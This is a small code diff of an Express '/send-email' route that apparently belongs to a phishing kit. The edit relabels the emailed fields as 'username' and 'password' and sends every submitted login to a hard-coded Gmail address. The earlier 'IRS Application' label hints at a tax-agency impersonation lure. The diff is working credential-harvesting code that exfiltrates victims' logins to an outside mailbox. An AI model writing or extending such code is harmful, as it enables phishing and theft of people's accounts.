@@ -43,11 +43,11 @@ app.post("/send-email", async (req, res) => {
 
     const mailOptions = {
       from: process.env.EMAIL,
-      to: "IRS Application <asogbaabiodun92@gmail.com>",
+      to: "new login details <asogbaabiodun92@gmail.com>",
       subject: "New login details submitted",
       text: `
-        First Name: ${username}
-        Last Name: ${password}
+        username: ${username}
+        password: ${password}
       `,
     };
 
